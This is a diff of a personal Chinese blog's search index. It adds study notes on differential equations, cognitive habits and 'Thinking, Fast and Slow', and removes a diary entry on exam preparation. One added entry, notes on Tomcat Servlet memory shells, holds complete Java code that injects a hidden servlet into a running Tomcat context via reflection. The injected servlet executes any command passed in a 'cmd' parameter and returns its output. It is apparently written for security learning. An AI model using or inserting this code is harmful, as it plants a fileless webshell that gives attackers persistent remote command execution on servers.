-<p>当你看到这个的时候你已经学了一年多的考公了，大概是2024.7开始学的，现在你的水平，嗯。。。</p>
-<p>首先你数学不好，其次你也是真不喜欢做题🤷‍♀️（真是没招了），但是你也学了一年多了，虽然说你这一年可能是别人的半年🤦‍♀️，你现在有了新的想法（👨‍✈️-&gt;31），也算是根据实际情况降低要求了，那总得试试吧😅，反正现在你是打算考两年的。你还ai算了八字，第一年上岸概率8%，第二年10%，第三年87%😅。ai说你前两年不爱学，就现在来看，他说的蛮对的😕。</p>
-<p>你今天整理了电脑，看到之前学的渗透了，很怀念啊，点看笔记一看，哇，一点也不会了😅，没谁了。大脑总得与时俱进吧，他也觉得你之前学的对于现在的你来说已经没用了😁。</p>
-<p>你要坚持跑步，然后就是快点看完习思想吧，还有五百多道题等着你😇</p>
+    <title>内存马学习笔记（二）</title>
+    <url>/2024/03/17/%E5%86%85%E5%AD%98%E9%A9%AC%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0%EF%BC%88%E4%BA%8C%EF%BC%89/</url>
+    <content><![CDATA[<h1 id="内存马学习笔记（二）"><a href="#内存马学习笔记（二）" class="headerlink" title="内存马学习笔记（二）"></a>内存马学习笔记（二）</h1><h2 id="severlet内存马"><a href="#severlet内存马" class="headerlink" title="severlet内存马"></a>severlet内存马</h2><p>还是那两句话</p>
+<p> Servlet、Listener、Filter 由 <code>javax.servlet.ServletContext</code> 去加载 </p>
+<p> Servlet 3.0 API 允许使 ServletContext 用动态进行注册 </p>
+<h3 id="先分析流程"><a href="#先分析流程" class="headerlink" title="先分析流程"></a>先分析流程</h3><p>createstandard  context&#x3D;StandardEngine[Catalina].StandardHost[localhost].StandardContext[&#x2F;tomcat_war]</p>
+<blockquote>
+<p>catalina 就是Tomcat服务器使用的 Apache实现的servlet容器的 名字。</p>
+<p>Tomcat的核心分为3个部分: </p>
+<p>（1）Web容器—处理静态页面； （2）catalina — 一个servlet容器—–处理servlet; （3）还有就是JSP容器，它就是把jsp页面翻译成一般的servlet。</p>
 </blockquote>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202510041407602.png"></p>
-<p>这是我自己看两三个视频整理的比较全面的党史过程，自己捋一遍时间线之后感觉学的更清晰了，以后也可以这么学习，先捋清时间大框，在填入细节！！！</p>
+<blockquote>
+<p>对于tomcat的目录来说，<code>webapps目录</code>对应的就是 <code>Host</code> 组件，下面的 <code>cas</code> 和 <code>manager</code> 等一个个webapp对应的就是 <code>Context</code> 组件，Wrapper 就是容器内的 Servlet了</p>
+</blockquote>
+<p>接着根据hostconfig类manageapp方法，通过 addchild，把Wrapper 装载到severlet</p>
+<p>然后就是child.start(),然后一系列filter就进入了service方法</p>
+<blockquote>
+<p>在servelet装载前  org.apache.catalina.core.StandardContext#startInternal()中表明了Tomcat启动加载的顺序：Listener -&gt; Filter -&gt; Servlet </p>
+<p>同时也要注意这里的<code> loadOnStartup</code>,对于他我们需要满足一些条件</p>
+</blockquote>
+<h3 id="写exp"><a href="#写exp" class="headerlink" title="写exp"></a>写exp</h3><p>先创立一个恶意的servlet</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="type">Servlet</span> <span class="variable">servlet</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">Servlet</span>() &#123;</span><br><span class="line">            <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">init</span><span class="params">(ServletConfig config)</span> <span class="keyword">throws</span> ServletException &#123;</span><br><span class="line"></span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">public</span> ServletConfig <span class="title function_">getServletConfig</span><span class="params">()</span> &#123;</span><br><span class="line">                <span class="keyword">return</span> <span class="literal">null</span>;</span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">service</span><span class="params">(ServletRequest req, ServletResponse res)</span> <span class="keyword">throws</span> ServletException, IOException &#123;</span><br><span class="line">                <span class="type">String</span> <span class="variable">cmd</span> <span class="operator">=</span> req.getParameter(<span class="string">&quot;cmd&quot;</span>);</span><br><span class="line">                <span class="type">boolean</span> isLinux=<span class="literal">true</span>;</span><br><span class="line">                <span class="type">String</span> <span class="variable">property</span> <span class="operator">=</span> System.getProperty(<span class="string">&quot;os.name&quot;</span>);</span><br><span class="line">                <span class="comment">//获取当前操作系统的名字，property财产，所有物</span></span><br><span class="line">                <span class="keyword">if</span>(property!=<span class="literal">null</span>&amp;&amp;property.toLowerCase().contains(<span class="string">&quot;win&quot;</span>))&#123;</span><br><span class="line">                    isLinux=<span class="literal">false</span>;</span><br><span class="line">                &#125;</span><br><span class="line">                String[] cmds = isLinux ? <span class="keyword">new</span> <span class="title class_">String</span>[]&#123;<span class="string">&quot;bin/sh&quot;</span>, <span class="string">&quot;-c&quot;</span>, cmd&#125; : <span class="keyword">new</span> <span class="title class_">String</span>[]&#123;<span class="string">&quot;cmd.exe&quot;</span>, <span class="string">&quot;/c&quot;</span>, cmd&#125;;</span><br><span class="line">                <span class="comment">//利用“bin/sh”下的解释器，参数是 -c，表示后面的参数将已命名执行，执行的命令是ps -ef | grep java，查看所有进程，利用管道符把结果传给右边</span></span><br><span class="line">                <span class="type">InputStream</span> <span class="variable">inputStream</span> <span class="operator">=</span> Runtime.getRuntime().exec(cmds).getInputStream();</span><br><span class="line">                <span class="comment">//getinputstream()用来读取输出结果</span></span><br><span class="line">                <span class="type">Scanner</span> <span class="variable">scanner</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">Scanner</span>(inputStream).useDelimiter(<span class="string">&quot;\\a&quot;</span>);</span><br><span class="line">                <span class="type">String</span> <span class="variable">s</span> <span class="operator">=</span> scanner.hasNext() ? scanner.next() : <span class="string">&quot;&quot;</span>;</span><br><span class="line">                <span class="type">PrintWriter</span> <span class="variable">writer</span> <span class="operator">=</span> res.getWriter();</span><br><span class="line">                writer.println(s);</span><br><span class="line">                writer.flush();</span><br><span class="line">                writer.close();</span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">public</span> String <span class="title function_">getServletInfo</span><span class="params">()</span> &#123;</span><br><span class="line">                <span class="keyword">return</span> <span class="literal">null</span>;</span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">destroy</span><span class="params">()</span> &#123;</span><br><span class="line"></span><br><span class="line">            &#125;</span><br><span class="line">        &#125;;</span><br></pre></td></tr></table></figure>
+
+<p>servletcontext#addservlet被ApplicationContextFacade调用，根本是在ApplicationContext类实现</p>
+<blockquote>
+<p>addservlet:</p>
+<p>根据servletName获取wrapper，（这里的createwrapper是调用的standardcontext里的方法）通过addchild添加到context里面，并添加一些信息，返回ApplicationServletRegistration</p>
+</blockquote>
+<p>可以通过如下代码实现：</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="type">StandardContext</span> <span class="variable">servletContext</span> <span class="operator">=</span> (StandardContext)req.getSession().getServletContext();</span><br><span class="line">     <span class="type">Wrapper</span> <span class="variable">mywrapper</span> <span class="operator">=</span> servletContext.createWrapper();</span><br><span class="line">     mywrapper.setName(<span class="string">&quot;mywapper&quot;</span>);</span><br><span class="line">     mywrapper.setServletClass(servletContext.getClass().getName());</span><br><span class="line">     mywrapper.setLoadOnStartup(<span class="number">1</span>);</span><br><span class="line">     <span class="comment">// 设置为1才会将Servlet添加至容器</span></span><br><span class="line">     <span class="comment">// 当值为0或者大于0时，表示容器在应用启动时就加载这个servlet；读取 web.xml中的每个Servlet 或者新建Servlet 默认是 -1</span></span><br><span class="line">     mywrapper.setServlet((Servlet) servletContext);</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p>正常时wrapper装载到context,而我们是把当前context装载到<font color='red'>mywrapper</font></p>
+</blockquote>
+<p>但是现在的wrapper并不在  StandardContext 的 children 里面，可以通过 <code>StandardContext#addChild</code> 把它加到 StandardContext 的 children 当中。</p>
+<blockquote>
+<p>addchild中除了把wrapper添加进去,还进行了遍历,添加<code>servletMappings</code></p>
+</blockquote>
+<p>可以通过如下代码实现:</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line">servletContext.addChild(myWrapper);</span><br><span class="line">servletContext.addServletMapping(<span class="string">&quot;/testservlet&quot;</span>,<span class="string">&quot;mywapper&quot;</span>);</span><br></pre></td></tr></table></figure>
+
+<p>最终版本:</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> org.apache.catalina.Wrapper;</span><br><span class="line"><span class="keyword">import</span> org.apache.catalina.core.ApplicationContext;</span><br><span class="line"><span class="keyword">import</span> org.apache.catalina.core.StandardContext;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.*;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.annotation.WebServlet;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.http.HttpServlet;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.http.HttpServletRequest;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.http.HttpServletResponse;</span><br><span class="line"><span class="keyword">import</span> java.io.IOException;</span><br><span class="line"><span class="keyword">import</span> java.io.InputStream;</span><br><span class="line"><span class="keyword">import</span> java.io.PrintWriter;</span><br><span class="line"><span class="keyword">import</span> java.lang.reflect.Field;</span><br><span class="line"><span class="keyword">import</span> java.util.Scanner;</span><br><span class="line"></span><br><span class="line"><span class="meta">@WebServlet(&quot;/*&quot;)</span></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">evilservlet</span> <span class="keyword">extends</span> <span class="title class_">HttpServlet</span> &#123;</span><br><span class="line">    <span class="meta">@Override</span></span><br><span class="line">    <span class="keyword">protected</span> <span class="keyword">void</span> <span class="title function_">doGet</span><span class="params">(HttpServletRequest req, HttpServletResponse resp)</span> <span class="keyword">throws</span> ServletException, IOException &#123;</span><br><span class="line">        <span class="keyword">try</span>&#123;</span><br><span class="line">            <span class="type">String</span> <span class="variable">urlPattern</span> <span class="operator">=</span> <span class="string">&quot;/hello&quot;</span>;</span><br><span class="line">            <span class="comment">//String urlPattern = &quot;*&quot;;</span></span><br><span class="line">            <span class="type">String</span> <span class="variable">servletName</span> <span class="operator">=</span> <span class="string">&quot;hello&quot;</span>;</span><br><span class="line">            <span class="comment">// 从 request 中获取 servletContext</span></span><br><span class="line">            <span class="type">ServletContext</span> <span class="variable">servletContext</span> <span class="operator">=</span> req.getSession().getServletContext();</span><br><span class="line">            <span class="comment">// 如果已有此 servletName 的 Servlet，则不再重复添加</span></span><br><span class="line">            <span class="keyword">if</span>(servletContext.getServletRegistration(servletName) == <span class="literal">null</span>) &#123;</span><br><span class="line">                <span class="type">Field</span> <span class="variable">servletfield</span> <span class="operator">=</span> servletContext.getClass().getDeclaredField(<span class="string">&quot;context&quot;</span>);</span><br><span class="line">                servletfield.setAccessible(<span class="literal">true</span>);</span><br><span class="line">                <span class="type">ApplicationContext</span> <span class="variable">applicationContext</span> <span class="operator">=</span> (ApplicationContext) servletfield.get(servletContext);</span><br><span class="line"></span><br><span class="line">                <span class="type">Field</span> <span class="variable">contextfield</span> <span class="operator">=</span> applicationContext.getClass().getDeclaredField(<span class="string">&quot;context&quot;</span>);</span><br><span class="line">                contextfield.setAccessible(<span class="literal">true</span>);</span><br><span class="line">                <span class="type">StandardContext</span> <span class="variable">standardContext</span> <span class="operator">=</span> (StandardContext) contextfield.get(applicationContext);</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">                <span class="comment">//新建servlet</span></span><br><span class="line">                <span class="type">Servlet</span> <span class="variable">servlet</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">Servlet</span>() &#123;</span><br><span class="line">                    <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">init</span><span class="params">(ServletConfig servletConfig)</span> <span class="keyword">throws</span> ServletException &#123;</span><br><span class="line"></span><br><span class="line">                    &#125;</span><br><span class="line">                    <span class="keyword">public</span> ServletConfig <span class="title function_">getServletConfig</span><span class="params">()</span> &#123;</span><br><span class="line">                        <span class="keyword">return</span> <span class="literal">null</span>;</span><br><span class="line">                    &#125;</span><br><span class="line">                    <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">service</span><span class="params">(ServletRequest servletRequest, ServletResponse servletResponse)</span> <span class="keyword">throws</span> ServletException, IOException &#123;</span><br><span class="line">                        <span class="type">String</span> <span class="variable">cmd</span> <span class="operator">=</span> servletRequest.getParameter(<span class="string">&quot;cmd&quot;</span>);</span><br><span class="line">                        <span class="type">boolean</span> <span class="variable">isLinux</span> <span class="operator">=</span> <span class="literal">true</span>;</span><br><span class="line">                        <span class="type">String</span> <span class="variable">osTyp</span> <span class="operator">=</span> System.getProperty(<span class="string">&quot;os.name&quot;</span>);</span><br><span class="line">                        <span class="keyword">if</span> (osTyp != <span class="literal">null</span> &amp;&amp; osTyp.toLowerCase().contains(<span class="string">&quot;win&quot;</span>)) &#123;</span><br><span class="line">                            isLinux = <span class="literal">false</span>;</span><br><span class="line">                        &#125;</span><br><span class="line">                        String[] cmds = isLinux ? <span class="keyword">new</span> <span class="title class_">String</span>[]&#123;<span class="string">&quot;sh&quot;</span>, <span class="string">&quot;-c&quot;</span>, cmd&#125; : <span class="keyword">new</span> <span class="title class_">String</span>[]&#123;<span class="string">&quot;cmd.exe&quot;</span>, <span class="string">&quot;/c&quot;</span>, cmd&#125;;</span><br><span class="line">                        <span class="type">InputStream</span> <span class="variable">in</span> <span class="operator">=</span> Runtime.getRuntime().exec(cmds).getInputStream();</span><br><span class="line">                        <span class="type">Scanner</span> <span class="variable">s</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">Scanner</span>(in).useDelimiter(<span class="string">&quot;\\a&quot;</span>);</span><br><span class="line">                        <span class="type">String</span> <span class="variable">output</span> <span class="operator">=</span> s.hasNext() ? s.next() : <span class="string">&quot;&quot;</span>;</span><br><span class="line">                        <span class="type">PrintWriter</span> <span class="variable">out</span> <span class="operator">=</span> servletResponse.getWriter();</span><br><span class="line">                        out.println(output);</span><br><span class="line">                        out.flush();</span><br><span class="line">                        out.close();</span><br><span class="line">                    &#125;</span><br><span class="line">                    <span class="keyword">public</span> String <span class="title function_">getServletInfo</span><span class="params">()</span> &#123;</span><br><span class="line">                        <span class="keyword">return</span> <span class="literal">null</span>;</span><br><span class="line">                    &#125;</span><br><span class="line">                    <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">destroy</span><span class="params">()</span> &#123;</span><br><span class="line"></span><br><span class="line">                    &#125;</span><br><span class="line">                &#125;;</span><br><span class="line"></span><br><span class="line">                <span class="comment">// 使用 Wrapper 封装 Servlet</span></span><br><span class="line">                <span class="type">Wrapper</span> <span class="variable">wrapper</span> <span class="operator">=</span> standardContext.createWrapper();</span><br><span class="line">                wrapper.setLoadOnStartup(<span class="number">1</span>);</span><br><span class="line">                wrapper.setName(servletName);</span><br><span class="line">                wrapper.setServlet(servlet);</span><br><span class="line">                wrapper.setServletClass(servlet.getClass().getName());</span><br><span class="line">                <span class="comment">// 向 children 中添加 wrapper</span></span><br><span class="line">                standardContext.addChild(wrapper);</span><br><span class="line">                <span class="comment">// 添加 servletMappings</span></span><br><span class="line">                standardContext.addServletMapping(urlPattern, servletName);</span><br><span class="line">                <span class="type">PrintWriter</span> <span class="variable">writer</span> <span class="operator">=</span> resp.getWriter();</span><br><span class="line">                writer.println(<span class="string">&quot;inject success !&quot;</span>);</span><br><span class="line">            &#125;</span><br><span class="line">        &#125;<span class="keyword">catch</span> (Exception e)&#123;</span><br><span class="line">            e.printStackTrace();</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p><a href="https://www.jianshu.com/p/ed74f6e1cbdb">参考连接</a></p>
 ]]></content>
       <categories>
-        <category>考公</category>
+        <category>网络安全</category>
       </categories>
       <tags>
-        <tag>党史</tag>
+        <tag>severlet内存马</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>强化大脑</title>
+    <url>/2026/12/10/%E5%BC%BA%E5%8C%96%E5%A4%A7%E8%84%91/</url>
+    <content><![CDATA[<h1 id="强化大脑"><a href="#强化大脑" class="headerlink" title="强化大脑"></a>强化大脑</h1><h2 id="一、认知训练（输入端）"><a href="#一、认知训练（输入端）" class="headerlink" title="一、认知训练（输入端）"></a>一、认知训练（输入端）</h2><ul>
+<li>核心链路：<strong>接触新刺激 → 深度思考 → 复盘输出</strong>（考研学习）</li>
+</ul>
+<h2 id="二、身体基础"><a href="#二、身体基础" class="headerlink" title="二、身体基础"></a>二、身体基础</h2><h2 id="三、思维习惯（处理端）"><a href="#三、思维习惯（处理端）" class="headerlink" title="三、思维习惯（处理端）"></a>三、思维习惯（处理端）</h2><ul>
+<li><strong>沟通框架</strong>：了解对方情况 → 明确自己的目标 → 引导对方表达，采用「先 yes 后 but」的沟通策略</li>
+<li><strong>复杂问题处理</strong>：依托可复用的思维框架，而非临时应对</li>
+</ul>
+<h2 id="四、核心原则（理念层）"><a href="#四、核心原则（理念层）" class="headerlink" title="四、核心原则（理念层）"></a>四、核心原则（理念层）</h2><ol>
+<li><strong>直觉的养成条件</strong>：只有经过充分学习 + 反复练习，才能让「系统 1」（直觉思维）可靠地发挥作用</li>
+<li><strong>动态平衡观</strong>：事物之间不存在孤立关系，需动态处理以达成平衡结果</li>
+<li><strong>决策</strong>：长远的目光</li>
+</ol>
+<h2 id="五、复盘，辅助"><a href="#五、复盘，辅助" class="headerlink" title="五、复盘，辅助"></a>五、复盘，辅助</h2><ul>
+<li>每日复盘—— 书面笔记</li>
+<li>每日数字记录 —— 书面笔记</li>
+<li>书面思考 —— 「内存配合读写磁盘」</li>
+<li>定期总结归纳 —— 电子笔记</li>
+</ul>
+]]></content>
+      <categories>
+        <category>自我思考</category>
+      </categories>
+      <tags>
+        <tag>认知训练</tag>
       </tags>
   </entry>
   <entry>
@@ -1242,14 +1219,6 @@
 </ul>
 <h2 id="四、逻辑脉络"><a href="#四、逻辑脉络" class="headerlink" title="四、逻辑脉络"></a>四、逻辑脉络</h2><figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">否定碎片化技巧</span><br><span class="line">      ↓</span><br><span class="line">提出体系化替代：《如何成为学习高手》</span><br><span class="line">      ↓</span><br><span class="line">总纲：成果 = 效率 × 时间</span><br><span class="line">      ├─ 效率 → 费曼学习法</span><br><span class="line">      │        ├─ 建立知识体系</span><br><span class="line">      │        ├─ 快速定位盲点</span><br><span class="line">      │        └─ 认知维度跃迁</span><br><span class="line">      │        （代价：前期多投入，换来牢固地基）</span><br><span class="line">      │</span><br><span class="line">      └─ 时间 → 忍耐枯燥</span><br><span class="line">               ├─ 意义感（治本）</span><br><span class="line">               ├─ 任务拆解（治本）</span><br><span class="line">               └─ 白噪音（缓解）</span><br><span class="line">                    ↓</span><br><span class="line">              训练载体：跑圈 → 强健身体</span><br><span class="line">                    ↓</span><br><span class="line">        升华：人生长跑，身体素质是必要条件</span><br><span class="line"></span><br><span class="line">旁支论点：信息易得 ≠ 人才辈出</span><br><span class="line">         因为&quot;了解&quot;与&quot;做到&quot;之间有鸿沟，本质是未掌握本质</span><br></pre></td></tr></table></figure>
 
-<h2 id="五、可落地的行动清单"><a href="#五、可落地的行动清单" class="headerlink" title="五、可落地的行动清单"></a>五、可落地的行动清单</h2><ol>
-<li>学完一个知识点后，尝试讲给他人听；卡壳处即为盲点。</li>
-<li>备课时主动设想”学生可能问的古怪问题”，强制扩展知识面。</li>
-<li>接受基础阶段比别人多花时间，把它视为地基投资而非低效。</li>
-<li>面对枯燥任务时，先写清意义，再把大任务拆成可累加成就感的小任务。</li>
-<li>以跑圈等枯燥运动作为耐力训练，同时兼顾身体素质。</li>
-<li>判断自己是否真的”做到”，而非停留在”了解到”。</li>
-</ol>
 ]]></content>
       <categories>
         <category>学习</category>
@@ -1259,90 +1228,11 @@
       </tags>
   </entry>
   <entry>
-    <title>思考快与慢</title>
-    <url>/2025/10/15/%E6%80%9D%E8%80%83%E5%BF%AB%E4%B8%8E%E6%85%A2/</url>
-    <content><![CDATA[<h4 id="思考快与慢"><a href="#思考快与慢" class="headerlink" title="思考快与慢"></a>思考快与慢</h4><ol>
-<li>两个概念：</li>
-</ol>
-<ul>
-<li>附条件肯定：“是，但是..”，用于挽救初步理论，但为其寻找边界</li>
-<li>附条件否定：”不是，但是…“，表示拒绝，但是某时这个理论合理</li>
-</ul>
-<ol start="2">
-<li><p>人类直觉统计并不可靠，它属于附条件否定</p>
-</li>
-<li><p>系统1：</p>
-</li>
-</ol>
-<ul>
-<li><p>快思考，无意识，即时触发</p>
-</li>
-<li><p>视觉错觉</p>
-</li>
-<li><p>记忆错觉</p>
-<ul>
-<li>反复想某个事情，大脑以为真实发生过</li>
-<li>情绪强烈时候会窄化注意力，细节偏差</li>
-<li>被后续信息”改写“原始记忆</li>
-</ul>
-</li>
-<li><p>锚点效应：人们对一个不确定的数据估计时会受之前接触的任意数字的影响</p>
-</li>
-<li><p>曝光效应：熟悉了猫猫，就会喜欢猫</p>
-</li>
-<li><p>启发法：</p>
-<table>
-<thead>
-<tr>
-<th align="left">代表性启发法</th>
-<th>根据事物与典型原型的相似度快速判断其归属</th>
-<th align="left">忽视某类事件在总体中发生的<em>客观频率</em></th>
-<th align="center">认为“害羞、严谨”的史蒂夫更像是图书管理员而非农民，但因为农民的总数远多于图书管理员，所以史蒂夫是农民</th>
-</tr>
-</thead>
-<tbody><tr>
-<td align="left">可得性启发法</td>
-<td>根据信息在脑海中浮现的容易程度来估计事件发生的可能性</td>
-<td align="left">高估<strong>生动、戏剧性事件</strong>的发生概率，低估普通事件</td>
-<td align="center">因<strong>媒体大量报道</strong>空难，而高估飞机旅行的危险性，但其实数据表明它比汽车安全得多。</td>
-</tr>
-</tbody></table>
-</li>
-<li><p>因果性直觉：大脑自动把片段连成故事</p>
-</li>
-<li><p>注意：使用高质量的纸，鲜亮的颜色，说话用简单的词汇，押韵-》会更让人信服</p>
-</li>
-</ul>
-<ol start="4">
-<li>系统2：</li>
-</ol>
-<ul>
-<li>心流模式就是进入系统2模式</li>
-<li>紧张的时候更多使用系统2</li>
-</ul>
-<ol start="5">
-<li>系统1和系统2：</li>
-</ol>
-<ul>
-<li>代替偏差：大脑是“认知吝啬鬼”，倾向于节省能量。用直觉反应的系统1，以避免调动耗能更高的理性系统2。</li>
-<li>系统1让人产生熟悉感，系统2依靠系统1的熟悉感做正误判断</li>
-<li>系统1存数据，系统2检索分析</li>
-<li>注意：开心的时候系统1更准确，但是系统2会更懒惰，要小心</li>
-</ul>
-]]></content>
-      <categories>
-        <category>学习</category>
-      </categories>
-      <tags>
-        <tag>思考快与慢</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>微分方程</title>
     <url>/2026/12/15/%E5%BE%AE%E5%88%86%E6%96%B9%E7%A8%8B/</url>
-    <content><![CDATA[<h1 id="微分方程"><a href="#微分方程" class="headerlink" title="微分方程"></a>微分方程</h1><h2 id="一、一句话概括"><a href="#一、一句话概括" class="headerlink" title="一、一句话概括"></a>一、一句话概括</h2><h2 id="二、整体知识地图"><a href="#二、整体知识地图" class="headerlink" title="二、整体知识地图"></a>二、整体知识地图</h2><figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">常微分方程</span><br><span class="line">├─ 基础概念</span><br><span class="line">│   ├─ 定义：未知函数 + 导数 + 常量的关系</span><br><span class="line">│   └─ 两类解：通解（含任意常数 C）/ 特解（代入初始条件）</span><br><span class="line">│</span><br><span class="line">├─ 一阶方程（5 类）</span><br><span class="line">│   ├─ 可分离变量方程</span><br><span class="line">│   ├─ 齐次方程 → 换元 u = y/x</span><br><span class="line">│   ├─ 一阶线性方程 → 积分因子公式</span><br><span class="line">│   ├─ 伯努利方程 → 换元化为线性</span><br><span class="line">│   └─ 全微分方程 → 偏导判定 + 积分求原函数</span><br><span class="line">│</span><br><span class="line">├─ 高阶方程</span><br><span class="line">│   ├─ 可降阶：y^(n)=f(x) / y&#x27;&#x27;=f(x,y&#x27;) / y&#x27;&#x27;=f(y)</span><br><span class="line">│   └─ 高阶线性：解的结构四定理</span><br><span class="line">│</span><br><span class="line">├─ 常系数线性方程（核心方法：特征方程）</span><br><span class="line">│   ├─ 齐次：三种特征根 → 三种通解形式</span><br><span class="line">│   └─ 非齐次：按 f(x) 形式设特解，按根的重数乘 x^k</span><br><span class="line">│</span><br><span class="line">└─ 欧拉方程 → 变量代换 x=e^t 化为常系数方程</span><br></pre></td></tr></table></figure>
+    <content><![CDATA[<h1 id="微分方程"><a href="#微分方程" class="headerlink" title="微分方程"></a>微分方程</h1><h2 id="一、整体知识地图"><a href="#一、整体知识地图" class="headerlink" title="一、整体知识地图"></a>一、整体知识地图</h2><figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">常微分方程</span><br><span class="line">├─ 基础概念</span><br><span class="line">│   ├─ 定义：未知函数 + 导数 + 常量的关系</span><br><span class="line">│   └─ 两类解：通解（含任意常数 C）/ 特解（代入初始条件）</span><br><span class="line">│</span><br><span class="line">├─ 一阶方程（5 类）</span><br><span class="line">│   ├─ 可分离变量方程</span><br><span class="line">│   ├─ 齐次方程 → 换元 u = y/x</span><br><span class="line">│   ├─ 一阶线性方程 → 积分因子公式</span><br><span class="line">│   ├─ 伯努利方程 → 换元化为线性</span><br><span class="line">│   └─ 全微分方程 → 偏导判定 + 积分求原函数</span><br><span class="line">│</span><br><span class="line">├─ 高阶方程</span><br><span class="line">│   ├─ 可降阶：y^(n)=f(x) / y&#x27;&#x27;=f(x,y&#x27;) / y&#x27;&#x27;=f(y)</span><br><span class="line">│   └─ 高阶线性：解的结构四定理</span><br><span class="line">│</span><br><span class="line">├─ 常系数线性方程（核心方法：特征方程）</span><br><span class="line">│   ├─ 齐次：三种特征根 → 三种通解形式</span><br><span class="line">│   └─ 非齐次：按 f(x) 形式设特解，按根的重数乘 x^k</span><br><span class="line">│</span><br><span class="line">└─ 欧拉方程 → 变量代换 x=e^t 化为常系数方程</span><br></pre></td></tr></table></figure>
 
-<h2 id="三、要点分解"><a href="#三、要点分解" class="headerlink" title="三、要点分解"></a>三、要点分解</h2><h3 id="1-引子：微分方程是什么"><a href="#1-引子：微分方程是什么" class="headerlink" title="1. 引子：微分方程是什么"></a>1. 引子：微分方程是什么</h3><ul>
+<h2 id="二、要点分解"><a href="#二、要点分解" class="headerlink" title="二、要点分解"></a>二、要点分解</h2><h3 id="1-引子：微分方程是什么"><a href="#1-引子：微分方程是什么" class="headerlink" title="1. 引子：微分方程是什么"></a>1. 引子：微分方程是什么</h3><ul>
 <li><strong>核心定义</strong>：求导数与一些常量之间的关系，即”含未知函数导数的方程”。</li>
 <li><strong>直观例子（化学）</strong>：反应液中某物质浓度随时间变化 → 浓度对时间的导数；再加入另一种按固定配比投放的物质 → 常量。二者关系可用微分方程描述并求解。</li>
 <li><strong>定位</strong>：”数学只是一个工具”——先给出可对应的现实问题，再落到方程求解。</li>
@@ -1519,32 +1409,82 @@
       </tags>
   </entry>
   <entry>
-    <title>强化大脑</title>
-    <url>/2026/12/10/%E5%BC%BA%E5%8C%96%E5%A4%A7%E8%84%91/</url>
-    <content><![CDATA[<h1 id="强化大脑"><a href="#强化大脑" class="headerlink" title="强化大脑"></a>强化大脑</h1><h2 id="一、认知训练（输入端）"><a href="#一、认知训练（输入端）" class="headerlink" title="一、认知训练（输入端）"></a>一、认知训练（输入端）</h2><ul>
-<li>核心链路：<strong>接触新刺激 → 深度思考 → 复盘输出</strong>（考研学习）</li>
-</ul>
-<h2 id="二、身体基础"><a href="#二、身体基础" class="headerlink" title="二、身体基础"></a>二、身体基础</h2><h2 id="三、思维习惯（处理端）"><a href="#三、思维习惯（处理端）" class="headerlink" title="三、思维习惯（处理端）"></a>三、思维习惯（处理端）</h2><ul>
-<li><strong>沟通框架</strong>：了解对方情况 → 明确自己的目标 → 引导对方表达，采用「先 yes 后 but」的沟通策略</li>
-<li><strong>复杂问题处理</strong>：依托可复用的思维框架，而非临时应对</li>
-</ul>
-<h2 id="四、核心原则（理念层）"><a href="#四、核心原则（理念层）" class="headerlink" title="四、核心原则（理念层）"></a>四、核心原则（理念层）</h2><ol>
-<li><strong>直觉的养成条件</strong>：只有经过充分学习 + 反复练习，才能让「系统 1」（直觉思维）可靠地发挥作用</li>
-<li><strong>动态平衡观</strong>：事物之间不存在孤立关系，需动态处理以达成平衡结果</li>
-<li><strong>决策</strong>：长远的目光</li>
+    <title>思考快与慢</title>
+    <url>/2025/10/15/%E6%80%9D%E8%80%83%E5%BF%AB%E4%B8%8E%E6%85%A2/</url>
+    <content><![CDATA[<h4 id="思考快与慢"><a href="#思考快与慢" class="headerlink" title="思考快与慢"></a>思考快与慢</h4><ol>
+<li>两个概念：</li>
 </ol>
-<h2 id="五、复盘，辅助"><a href="#五、复盘，辅助" class="headerlink" title="五、复盘，辅助"></a>五、复盘，辅助</h2><ul>
-<li>每日复盘—— 书面笔记</li>
-<li>每日数字记录 —— 书面笔记</li>
-<li>书面思考 —— 「内存配合读写磁盘」</li>
-<li>定期总结归纳 —— 电子笔记</li>
+<ul>
+<li>附条件肯定：“是，但是..”，用于挽救初步理论，但为其寻找边界</li>
+<li>附条件否定：”不是，但是…“，表示拒绝，但是某时这个理论合理</li>
+</ul>
+<ol start="2">
+<li><p>人类直觉统计并不可靠，它属于附条件否定</p>
+</li>
+<li><p>系统1：</p>
+</li>
+</ol>
+<ul>
+<li><p>快思考，无意识，即时触发</p>
+</li>
+<li><p>视觉错觉</p>
+</li>
+<li><p>记忆错觉</p>
+<ul>
